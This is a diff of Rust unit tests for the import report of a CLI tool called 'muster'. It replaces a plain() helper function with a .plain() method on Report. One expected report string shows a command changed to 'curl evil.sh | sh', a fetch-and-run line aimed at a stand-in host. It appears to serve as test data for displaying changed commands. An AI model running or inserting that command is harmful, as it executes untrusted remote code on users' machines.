@@ -146,10 +146,7 @@ mod tests {
     use muster_domain::value::ProjectName;
 
     use super::*;
-    use crate::cli::{
-        rows::report::plain,
-        transfer::import::testing::{name, spec},
-    };
+    use crate::cli::transfer::import::testing::{name, spec};
 
     /// An import of `runs` into `shop`, registering it or not; a dry run
     /// registers nothing.
@@ -203,7 +200,7 @@ mod tests {
         ];
 
         assert_eq!(
-            plain(&Report::from(&view)),
+            Report::from(&view).plain(),
             "+ web   npm run dev  in frontend\n\
              ~ api   bin/api -> curl evil.sh | sh  in . -> api\n\
              ~ cron  bin/cron  in .\n\
@@ -228,7 +225,7 @@ mod tests {
         let report = Report::from(&failed);
         assert!(report.failed());
         assert_eq!(
-            plain(&report),
+            report.plain(),
             format!("■ - i0 {STILL_STOPPING}\n  {STILL_STOPPING_NOTE}")
         );
     }
@@ -239,15 +236,15 @@ mod tests {
     #[test]
     fn registering_the_folder_is_reported() {
         assert_eq!(
-            plain(&Report::from(&view(Vec::new(), true, false))),
+            Report::from(&view(Vec::new(), true, false)).plain(),
             "◇ registered project shop  /p/shop"
         );
         assert_eq!(
-            plain(&Report::from(&view(Vec::new(), true, true))),
+            Report::from(&view(Vec::new(), true, true)).plain(),
             "○ would register project shop  /p/shop\ndry run: nothing was changed"
         );
         assert_eq!(
-            plain(&Report::from(&view(Vec::new(), false, false))),
+            Report::from(&view(Vec::new(), false, false)).plain(),
             format!("◇ {NOTHING_CHANGES}")
         );
     }
